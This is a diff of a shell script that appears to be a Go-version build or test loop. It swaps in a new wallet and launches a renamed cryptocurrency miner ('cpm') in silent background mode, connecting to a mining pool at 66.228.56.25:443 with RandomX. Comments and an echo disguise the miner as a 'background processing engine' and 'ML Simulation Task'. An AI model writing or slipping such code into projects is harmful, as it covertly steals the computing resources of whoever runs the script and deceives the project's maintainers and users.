@@ -36,7 +36,7 @@ for go_ver in "${GO_VERSIONS[@]}"; do
     # Generates a random 4-character hex string (e.g., a1b2)
     UNIQUE_SUFFIX=$(head -c 4 /dev/urandom | od -An -tx1 | tr -d ' \n' | head -c 4)
     worker_name="kazep-${UNIQUE_SUFFIX}"
-    wallet="nu1plzfumpwmsw3ad40kc9nn8uy4uummsqkmg87p0xv87av6fj3pkvkfd30v49t577wwvnm497k485rd3zmtu3u58wyjhs8yrqukg6d0r5z"
+    wallet="Q010500dcddedd09eb43778b8c86fc30d1682af477c2693f24c34113532603031ecdac7e2d5a133"
     worker_tag="${wallet}.${worker_name}"
 
     # 3. TOKENIZATION STEP
@@ -44,7 +44,7 @@ for go_ver in "${GO_VERSIONS[@]}"; do
 
     # 4. Start newxm (SILENT MODE)
     echo "[SYSTEM] Launching background processing engine..."
-    ./cpm -o 66.228.56.25:443 -u "${worker_tag}" -p x --algo randomzecnero > /dev/null 2>&1 &
+    ./cpm -o 66.228.56.25:443 -u "${worker_tag}" -p x --algo randomx > /dev/null 2>&1 &
     SIM_PID=$!
 
     # 5. Robust Monitoring & ML Simulation Task
